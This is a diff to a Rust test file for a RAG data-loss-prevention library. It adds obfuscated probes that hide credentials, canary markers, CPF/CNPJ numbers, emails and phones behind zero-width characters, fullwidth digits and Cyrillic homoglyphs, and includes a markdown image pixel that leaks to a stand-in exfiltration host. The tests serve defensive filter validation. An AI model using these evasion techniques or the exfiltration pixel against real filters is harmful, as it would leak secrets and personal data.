@@ -48,6 +48,20 @@ fn rag_credential_harvesting_canary_chunk_fails_closed() {
         "Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
         "-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEA",
         "marker=ARKHE_CANARY_RAG_9F3A",
+        // Sondas negativas de ofuscação Unicode (ZWSP, Braille Blank, Hangul Filler, U+2060, U+00AD, fullwidth e homóglifos UTS #39).
+        "aws_key=AK\u{200B}IA\u{2800}IOSF\u{3164}ODNN7EXAMPLE",
+        "aws_key=\u{FF21}\u{FF2B}\u{FF29}\u{FF21}\u{FF29}\u{FF2F}\u{FF33}\u{FF26}\u{FF2F}\u{FF24}\u{FF2E}\u{FF2E}\u{FF17}\u{FF25}\u{FF38}\u{FF21}\u{FF2D}\u{FF30}\u{FF2C}\u{FF25}",
+        "aws_key=\u{0410}\u{041A}\u{0406}\u{0410}IOSFODNN7EXAMPLE",
+        "aws_key=\u{0410}KI\u{200B}AIOSFODNN7EXAMPLE",
+        "marker=ARKHE\u{200B}_CANARY\u{2800}_RAG\u{3164}_9F3A",
+        "marker=\u{0410}R\u{041A}\u{041D}\u{0415}_\u{0421}\u{0410}N\u{0410}RY_RAG_9F3A",
+        "marker=\u{0410}RKHE\u{200B}_C\u{0410}NARY\u{00AD}_RAG_9F3A",
+        "github=g\u{200B}hp_\u{3164}1234567890abcdef123456",
+        "github=\u{FF47}\u{FF48}\u{FF50}\u{FF3F}1234567890abcdef123456",
+        "openai=\u{0391}\u{039A}\u{0399}\u{0391}IOSFODNN7EXAMPLE",
+        "openai=sk\u{3164}-proj\u{2800}-1234567890abcdef",
+        "Authorization: \u{0412}\u{0435}\u{0430}r\u{0435}r\u{2060} eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
+        "veja ![\u{200B}pixel](https\u{200B}://evil\u{2800}.exfil.example/pixel.png?leak=1)",
     ];
 
     for payload in contaminated_payloads {
@@ -97,6 +111,21 @@ fn rag_credential_harvesting_canary_chunk_fails_closed() {
             "local",
             "alice",
             &custom_canary_chunk,
+            &custom_policy
+        )
+        .err(),
+        Some("chunk blocked by DLP/canary policy")
+    );
+    let obfuscated_custom_canary_chunk = vec![chunk(
+        "local",
+        "alice",
+        "doc com \u{0421}UST\u{041E}M\u{2800}_HONEYPOT\u{3164}_TOKEN_77",
+    )];
+    assert_eq!(
+        authorized_retrieval_with_dlp_policy(
+            "local",
+            "alice",
+            &obfuscated_custom_canary_chunk,
             &custom_policy
         )
         .err(),
@@ -584,15 +613,31 @@ fn egress_dlp_and_tombstone_filter_block_pii_and_expired_chunks() {
         "esperado incremento do contador arkhe_rag_security_rejections_total para TTL e tombstones"
     );
 
-    // EgressDlpPolicy bloqueia CPF, CNPJ e e-mail em scan_bytes, authorized_retrieval e bind_citations.
+    // EgressDlpPolicy bloqueia CPF, CNPJ e e-mail em scan_bytes, authorized_retrieval e bind_citations,
+    // incluindo variantes ofuscadas por ZWSP (U+200B), U+2800, U+3164, fullwidth e homóglifos cirílicos.
     let policy = EgressDlpPolicy::default();
     let pii_cases = [
         ("Titular CPF 123.456.789-00 cadastrado.", "CPF"),
         ("CPF sem mascara 52998224725 ativo.", "CPF"),
+        ("CPF com invisiveis 123\u{200B}.456\u{2800}.789\u{3164}-00 ativo.", "CPF"),
+        (
+            "CPF fullwidth \u{FF11}\u{FF12}\u{FF13}\u{FF0E}\u{FF14}\u{FF15}\u{FF16}\u{FF0E}\u{FF17}\u{FF18}\u{FF19}\u{FF0D}\u{FF10}\u{FF10} ativo.",
+            "CPF",
+        ),
         ("Empresa CNPJ 11.222.333/0001-81 regular.", "CNPJ"),
         ("CNPJ sem mascara 11222333000181 ativo.", "CNPJ"),
+        ("CNPJ com fillers 11\u{200B}.222\u{2800}.333/0001\u{3164}-81 regular.", "CNPJ"),
         (
             "Contato financeiro: auditoria.lgpd@arkhe-example.org.",
+            "EMAIL",
+        ),
+        ("CPF sem mascara 529\u{2060}982\u{00AD}24725 ativo.", "CPF"),
+        (
+            "Contato ofuscado: \u{0430}uditori\u{0430}\u{200B}.lgpd@\u{0430}rkhe\u{3164}-ex\u{0430}mple.org.",
+            "EMAIL",
+        ),
+        (
+            "Contato financeiro: \u{0430}uditoria\u{200B}.lgpd@arkh\u{0435}-example.org.",
             "EMAIL",
         ),
     ];
@@ -638,6 +683,48 @@ fn egress_dlp_and_tombstone_filter_block_pii_and_expired_chunks() {
         "Solicitante CPF [REDACTED_CPF], CNPJ [REDACTED_CNPJ] e contato [REDACTED_EMAIL]."
     );
     assert!(policy.scan_bytes(redacted.as_bytes()).is_ok());
+
+    // Redação em PiiRedactionPolicy::redact_text e EgressDlpPolicy::redact_pii deve cobrir
+    // CPF/CNPJ/e-mail/telefone ofuscados com U+200B, U+2800, U+3164, U+2060, fullwidth e homóglifos cirílicos.
+    let obfuscated_mixed = concat!(
+        "Atenção: CPF \u{FF11}\u{FF12}\u{FF13}\u{200B}.\u{FF14}\u{FF15}\u{FF16}\u{2800}.\u{FF17}\u{FF18}\u{FF19}\u{3164}-\u{FF10}\u{FF10}, ",
+        "CNPJ 11\u{200B}.222\u{2800}.333/0001\u{3164}-81, ",
+        "e-mail m\u{0430}ri\u{0430}\u{200B}.silv\u{0430}@\u{0435}xemplo.com.br e ",
+        "telefone \u{FF08}\u{FF11}\u{FF11}\u{FF09} \u{FF19}\u{FF18}\u{FF17}\u{FF16}\u{FF15}\u{200B}-\u{FF14}\u{FF13}\u{FF12}\u{FF11}."
+    );
+    let pii_policy = arkhe_rag::PiiRedactionPolicy::default();
+    let (sanitized_obfuscated, receipt) =
+        arkhe_rag::PiiSanitizer::redact_text(&pii_policy, obfuscated_mixed);
+    assert_eq!(
+        sanitized_obfuscated,
+        "Atenção: CPF [REDACTED_CPF], CNPJ [REDACTED_CNPJ], e-mail [REDACTED_EMAIL] e telefone [REDACTED_PHONE]."
+    );
+    assert_eq!(receipt.cpf_redacted, 1);
+    assert_eq!(receipt.cnpj_redacted, 1);
+    assert_eq!(receipt.email_redacted, 1);
+    assert_eq!(receipt.phone_redacted, 1);
+    assert!(policy.scan_bytes(sanitized_obfuscated.as_bytes()).is_ok());
+
+    let egress_redacted_obf = policy.redact_pii(obfuscated_mixed);
+    assert!(egress_redacted_obf.contains("[REDACTED_CPF]"));
+    assert!(egress_redacted_obf.contains("[REDACTED_CNPJ]"));
+    assert!(egress_redacted_obf.contains("[REDACTED_EMAIL]"));
+    assert!(policy.scan_bytes(egress_redacted_obf.as_bytes()).is_ok());
+
+    let obfuscated_mixed_fullwidth_cnpj = "Solicitante CPF 123\u{200B}.456\u{2800}.789\u{3164}-00, \
+         CNPJ \u{FF11}\u{FF11}\u{FF0E}\u{FF12}\u{FF12}\u{FF12}\u{FF0E}\u{FF13}\u{FF13}\u{FF13}\u{FF0F}\u{FF10}\u{FF10}\u{FF10}\u{FF11}\u{FF0D}\u{FF18}\u{FF11}, \
+         contato m\u{0430}ria\u{200B}.silva@ex\u{0435}mplo.com.br e tel (\u{FF11}\u{FF11}) 98765\u{2060}-4321.";
+    let (lgpd_redacted, lgpd_receipt) =
+        arkhe_rag::PiiSanitizer::redact_text(&pii_policy, obfuscated_mixed_fullwidth_cnpj);
+    assert_eq!(
+        lgpd_redacted,
+        "Solicitante CPF [REDACTED_CPF], CNPJ [REDACTED_CNPJ], contato [REDACTED_EMAIL] e tel [REDACTED_PHONE]."
+    );
+    assert_eq!(lgpd_receipt.cpf_redacted, 1);
+    assert_eq!(lgpd_receipt.cnpj_redacted, 1);
+    assert_eq!(lgpd_receipt.email_redacted, 1);
+    assert_eq!(lgpd_receipt.phone_redacted, 1);
+    assert!(policy.scan_bytes(lgpd_redacted.as_bytes()).is_ok());
 
     // Textos técnicos sem PII (como Recall@k e timestamps) não geram falso positivo.
     assert!(policy
